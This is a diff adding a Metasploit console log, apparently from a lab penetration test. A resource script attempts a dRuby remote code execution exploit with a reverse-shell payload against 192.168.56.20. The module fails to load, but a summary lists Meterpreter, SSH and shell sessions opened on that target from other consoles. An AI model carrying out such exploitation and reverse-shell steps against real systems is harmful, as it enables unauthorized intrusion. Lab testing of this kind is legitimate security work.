@@ -1,0 +1,29 @@
+msf_rc=0 (drb)
+[-] No results from search
+[-] Failed to load module: exploit/linux/misc/drb_remote_codeexec
+[-] Unknown command: run. Run the help command for more details.
+--- drb full log tail
+resource (/tmp/p2/drb.rc)> use exploit/linux/misc/drb_remote_codeexec
+[-] No results from search
+[-] Failed to load module: exploit/linux/misc/drb_remote_codeexec
+resource (/tmp/p2/drb.rc)> set URI druby://192.168.56.20:9000
+URI => druby://192.168.56.20:9000
+resource (/tmp/p2/drb.rc)> set PAYLOAD cmd/unix/reverse
+PAYLOAD => cmd/unix/reverse
+resource (/tmp/p2/drb.rc)> run
+[-] Unknown command: run. Run the help command for more details.
+resource (/tmp/p2/drb.rc)> sleep 25
+resource (/tmp/p2/drb.rc)> sessions -l
+
+Active sessions
+===============
+
+No active sessions.
+
+resource (/tmp/p2/drb.rc)> exit -y
+
+=== all sessions across the consoles ===
+[*] Meterpreter session 1 opened (192.168.56.10:4446 -> 192.168.56.20:38863) at 2026-12-26 13:57:48 -0500
+[*] SSH session 1 opened (192.168.56.10:41069 -> 192.168.56.20:22) at 2026-12-26 13:56:26 -0500
+[*] Command shell session 1 opened (192.168.56.10:4455 -> 192.168.56.20:51536) at 2026-12-26 13:53:25 -0500
+=== END PART 2 ===
